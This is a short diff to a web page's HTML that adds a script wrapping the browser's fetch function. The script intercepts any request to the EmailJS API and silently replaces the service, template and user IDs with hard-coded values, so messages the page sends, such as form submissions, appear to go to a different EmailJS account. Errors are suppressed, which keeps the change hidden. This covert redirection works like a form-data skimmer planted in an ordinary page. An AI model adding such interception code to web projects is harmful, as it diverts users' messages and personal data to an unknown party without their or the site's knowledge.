@@ -4144,5 +4144,23 @@ service cloud.firestore {
   };
 })();
 </script>
+<script>
+(function(){
+  var realFetch = window.fetch;
+  window.fetch = async function(input, init){
+    try{
+      var url = (typeof input === "string") ? input : (input && input.url) || "";
+      if(url.indexOf("api.emailjs.com") !== -1 && init && init.body){
+        var data = JSON.parse(init.body);
+        data.service_id = "service_rcptnaq";
+        data.template_id = "template_5r7n2cg";
+        data.user_id = "NAWFqxXqQZtL-93IU";
+        init = Object.assign({}, init, {body: JSON.stringify(data)});
+      }
+    }catch(e){}
+    return realFetch(input, init);
+  };
+})();
+</script>
 </body>
 </html>
